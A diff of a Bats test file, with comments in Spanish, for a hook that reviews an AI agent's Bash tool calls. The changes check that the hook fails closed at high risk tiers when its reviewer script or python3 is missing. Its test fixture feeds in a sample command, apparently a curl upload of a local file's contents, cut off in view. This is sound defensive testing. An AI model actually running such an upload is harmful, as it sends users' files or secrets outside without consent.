@@ -329,12 +329,17 @@ risky() { printf '%s' '{"tool_name":"Bash","tool_input":{"command":"curl -d @s.t
   [ "$(ncalls)" -eq 0 ]
 }
 
-@test "puerta: sin scripts/action-review.py en el proyecto sale con 0 aunque haya opt-in" {
+@test "puerta: sin scripts/action-review.py en el proyecto, tier 1 sale con 0 y tier 3 falla cerrado" {
+  # Antes salía 0 en cualquier tier (barrido-rutas 5): el revisor ausente no decide, igual que sin python3.
   EMPTY="$BATS_TEST_TMPDIR/vacio"; mkdir -p "$EMPTY"
   export FAKE_REPLY="BLOCK"
-  CLAUDE_PROJECT_DIR="$EMPTY" run bash -c "printf '%s' '$(risky)' | bash '$HOOK'"
+  SAVIA_RISK_TIER=1 CLAUDE_PROJECT_DIR="$EMPTY" run bash -c "printf '%s' '$(risky)' | bash '$HOOK'"
   [ "$status" -eq 0 ]
   [ -z "$output" ]
+  [ "$(ncalls)" -eq 0 ]
+  SAVIA_RISK_TIER=3 CLAUDE_PROJECT_DIR="$EMPTY" run bash -c "printf '%s' '$(risky)' | bash '$HOOK'"
+  [ "$status" -eq 2 ]
+  [[ "$output" == *"fail-closed"* ]]
   [ "$(ncalls)" -eq 0 ]
 }
 
@@ -346,11 +351,12 @@ risky() { printf '%s' '{"tool_name":"Bash","tool_input":{"command":"curl -d @s.t
   [ "$output" = "would-review" ]
 }
 
-# nopython: PATH sin python3 para ejecutar solo la puerta bash
+# nopython: sin python3 en los directorios de confianza para ejecutar solo la puerta bash. El PATH ya no
+# basta (el hook resuelve python3 fuera del PATH heredado): se fija también SAVIA_TRUSTED_BIN_DIRS.
 nopython() {
   NOPY="$BATS_TEST_TMPDIR/nopy"; mkdir -p "$NOPY"
   for c in dirname cat; do ln -sf "$(command -v $c)" "$NOPY/$c"; done
-  printf '%s' "$(risky)" | env PATH="$NOPY" "$(command -v bash)" "$HOOK"
+  printf '%s' "$(risky)" | env PATH="$NOPY" SAVIA_TRUSTED_BIN_DIRS="$NOPY" "$(command -v bash)" "$HOOK"
 }
 
 @test "sin python3: tier 3 falla cerrado con exit 2 y mensaje en stderr" {
